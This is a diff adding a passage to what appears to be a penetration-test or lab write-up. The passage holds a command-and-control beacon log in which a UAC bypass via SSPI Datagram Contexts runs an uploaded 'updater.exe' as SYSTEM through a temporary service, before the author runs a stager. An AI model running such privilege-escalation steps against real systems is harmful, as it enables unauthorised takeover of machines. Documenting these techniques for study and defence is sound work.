@@ -391,5 +391,33 @@ smb: \>
 
 Then ill upload it to the system through SMB
 
+```python
++--- Task [4dbd4501] closed ----------------------------------------------------------+
+
+[31/12 23:56:53] ethan [24974dde] beacon > uacbybass sspi "C:\\IT\\updater.exe"
+[31/12 23:56:53] [*] Task: UAC Bypass (SSPI Datagram Contexts)
+[31/12 23:56:55] [*] Agent called server, sent [10.10 Kb]
+[31/12 23:56:55] [+] BOF output
+
+	SspiUacBypass - Bypassing UAC with SSPI Datagram Contexts
+	by @splinter_code
+Forging a token from a fake Network Authentication through Datagram Contexts
+Network Authentication token forged correctly, handle --> 0x8a0
+Forged Token Session ID set to 0. Older Win version detected, lsasrv!LsapApplyLoopbackSessionId probably not present here...
+Bypass Success! Now impersonating the forged token... Loopback network auth should be seen as elevated now
+Invoking CreateSvcRpc (by @x86matthew)
+Connecting to \\127.0.0.1\pipe\ntsvcs RPC pipe
+Opening service manager...
+Creating temporary service...
+Executing 'C:\\IT\\updater.exe' as SYSTEM user...
+Deleting temporary service...
+Finished
+[31/12 23:56:55] [+] BOF finished
+
++--- Task [24974dde] closed ----------------------------------------------------------+
+```
+
+Then ill run the stager
+
 
 
